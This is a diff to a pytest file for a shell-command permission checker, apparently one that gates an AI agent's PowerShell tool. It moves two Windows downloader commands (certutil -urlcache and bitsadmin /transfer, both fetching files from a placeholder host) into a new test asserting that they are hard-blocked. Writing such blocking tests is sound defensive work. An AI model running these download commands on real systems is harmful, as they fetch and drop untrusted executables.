@@ -28,8 +28,6 @@ def test_allowlist_permits_explicit_readonly_commands(cmd: str) -> None:
 
 
 @pytest.mark.parametrize("cmd", [
-    "certutil -urlcache -f http://exemplo/x.exe x.exe",
-    "bitsadmin /transfer job http://exemplo/a C:\\a",
     "wmic process list",
     "npm run deploy",
     "python script_desconhecido.py",
@@ -41,6 +39,16 @@ def test_allowlist_blocks_unknown_or_write_commands_for_confirmation(cmd: str) -
     dec = cp.evaluate_shell_command(cmd)
     assert dec.level == cp.CONFIRM_LOW and dec.needs_confirmation
     assert avaliar("PowerShell", {"command": cmd}, confirmado=False, pasta_livre=LIVRE)[0] == "confirmar"
+
+
+@pytest.mark.parametrize("cmd", [
+    "certutil -urlcache -f http://exemplo/x.exe x.exe",
+    "bitsadmin /transfer job http://exemplo/a C:\\a",
+])
+def test_lolbin_downloaders_are_hard_blocked(cmd: str) -> None:
+    dec = cp.evaluate_shell_command(cmd)
+    assert dec.level == cp.BLOCKED
+    assert avaliar("PowerShell", {"command": cmd}, confirmado=True, pasta_livre=LIVRE)[0] == "proibido"
 
 
 @pytest.mark.parametrize("cmd", [
